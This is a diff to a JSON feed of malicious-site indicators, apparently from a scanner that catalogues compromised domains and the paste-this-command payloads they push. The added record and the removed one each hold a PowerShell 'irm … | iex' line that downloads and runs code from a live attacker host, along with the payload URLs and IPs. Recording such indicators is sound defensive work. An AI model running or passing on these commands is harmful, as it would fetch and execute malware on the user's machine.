@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "situsjudibolaresmis.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/812acd0fcc689972"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://browse-gh-codes.beer/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29936482",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browse-gh-codes.beer/812acd0fcc689972'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/812acd0fcc689972"
+    ],
+    "ReportId": "cmx5olom209ym0oml58cxaomx",
+    "ScannedAt": "2026-12-02T05:24:40.356000+00:00"
+  },
+  {
     "UrlDomain": "lovefoundation.org",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -11152,24 +11176,5 @@
     ],
     "ReportId": "cmwvv889y0fph0nmlsrt9wspk",
     "ScannedAt": "2026-11-25T08:32:28.216000+00:00"
-  },
-  {
-    "UrlDomain": "stratasia.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/click/8d6a62fbc425bc67"
-    ],
-    "IP": [
-      "198.54.114.225"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/click/8d6a62fbc425bc67')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/click/8d6a62fbc425bc67"
-    ],
-    "ReportId": "cmwvnxzc10fac0nmlrhg9rp82",
-    "ScannedAt": "2026-11-25T05:08:32.722000+00:00"
   }
 ]
